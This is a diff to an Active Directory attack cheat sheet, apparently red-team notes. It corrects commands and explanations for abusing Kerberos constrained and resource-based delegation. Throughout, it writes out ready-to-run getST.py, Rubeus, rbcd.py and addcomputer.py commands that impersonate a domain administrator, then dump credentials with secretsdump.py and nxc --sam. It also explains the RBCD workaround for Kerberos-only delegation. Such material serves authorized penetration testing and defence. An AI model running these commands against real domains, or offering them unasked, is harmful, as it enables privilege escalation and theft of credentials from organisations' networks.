@@ -79,7 +79,8 @@ getST.py -spn 'cifs/target.domain.local' -impersonate administrator -dc-ip DC_IP
 export KRB5CCNAME=administrator.ccache
 secretsdump.py -k -no-pass administrator@target.domain.local        # proof: admin on target
 # Alternate-service-name swap: one allowed SPN -> many services on the host
-getST.py -spn 'cifs/target' -impersonate administrator -altservice 'ldap,host,http,mssql,cifs' 'domain.local/svc-web:Password123'
+# getST -altservice takes ONE service/SPN per run (Rubeus /altservice accepts a comma list)
+getST.py -spn 'cifs/target.domain.local' -impersonate administrator -altservice 'ldap/target.domain.local' -dc-ip DC_IP 'domain.local/svc-web:Password123'
 ```
 
 ```powershell
@@ -88,7 +89,7 @@ Rubeus.exe s4u /user:svc-web /rc4:<NTLM> /impersonateuser:administrator /msdsspn
 Rubeus.exe s4u /user:svc-web /aes256:<key> /impersonateuser:administrator /msdsspn:'cifs/target' /altservice:ldap,host /ptt
 ```
 
-Protocol transition (`TRUSTED_TO_AUTH_FOR_DELEGATION`) → impersonate without the user authenticating. Without it, the S4U2self step usually still yields a forwardable ticket for non-"sensitive" accounts.
+**Protocol transition vs Kerberos-only constrained delegation:** S4U2self returns a *forwardable* ticket only when the requesting account has `TRUSTED_TO_AUTH_FOR_DELEGATION` (protocol transition, "use any authentication protocol"), and the impersonated user is not marked sensitive or in Protected Users. Classic S4U2proxy requires that forwardable ticket, so with protocol transition you can impersonate without the user ever authenticating. With Kerberos-only constrained delegation the S4U2self ticket comes back non-forwardable and S4U2proxy to `msDS-AllowedToDelegateTo` fails. The documented workaround (Shamir, *Wagging the Dog*) uses RBCD: S4U2proxy for *resource-based* delegation accepts a non-forwardable ticket and returns a forwardable one. Configure RBCD from an account you control to the constrained-delegation service account, run S4U2self + S4U2proxy against that service to get a forwardable ticket, then pass it as the additional ticket in the constrained S4U2proxy (`getST.py ... -additional-ticket ticket.ccache`, Rubeus `s4u /tgs:`). The older Bronze Bit flag-flip (CVE-2020-17049) is patched; Microsoft moved the fix to enforcement in 2021 updates.
 
 ---
 
@@ -105,7 +106,7 @@ export KRB5CCNAME=administrator.ccache
 nxc smb target.domain.local -k --sam                        # proof: admin on target
 # 4. CLEANUP
 rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action flush -dc-ip DC_IP domain.local/user:pass
-addcomputer.py -computer-name 'EVIL$' -action delete -dc-ip DC_IP domain.local/user:pass
+addcomputer.py -computer-name 'EVIL$' -delete -dc-ip DC_IP domain.local/user:pass
 ```
 
 ```powershell
